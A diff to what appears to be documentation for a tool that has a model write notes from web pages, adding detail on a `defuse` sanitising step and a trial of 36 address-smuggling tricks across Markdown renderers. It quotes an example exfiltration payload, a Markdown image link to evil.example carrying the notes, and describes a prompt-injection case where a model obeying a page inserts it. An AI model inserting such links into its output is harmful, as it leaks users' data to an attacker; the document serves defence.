@@ -80,10 +80,16 @@ only `notes.md` was written.
   requests go.
 - The notes can be wrong or hostile: they are whatever the pages and the model produced.
   Read them as you would read the pages.
-- Before the notes are saved, `defuse` takes the force out of what a viewer would act on:
-  HTML, images, link definitions, and links to pages that are not in `sources.txt`. The
-  words and the addresses stay as text. Without it a model that obeys a page could put
+- Before the notes are saved, `defuse` removes what a viewer would load by itself: HTML,
+  images, link definitions, and Markdown links to pages that are not in `sources.txt`.
+  Without it a model that obeys a page could put
   `![x](https://evil.example/c.png?d=<your notes>)` into the notes, and a Markdown viewer
   that loads remote images would send them. Portun does not see what another program does
   with a file; this step is part of the plan, not of the language.
+- What `defuse` leaves: the words and the addresses stay as text. In a trial with 36 ways
+  to smuggle an address and five Markdown renderers, nothing loaded by itself in any of
+  them. In the renderer that follows GitHub-flavoured Markdown, 33 of the 36 left a bare
+  address that the renderer makes clickable: a person who clicks it sends what the address
+  carries. Extensions that belong to one viewer, such as diagram blocks, were not tried.
+  Read the notes as you would read a page from a stranger.
 - One page that fails to load stops the run.
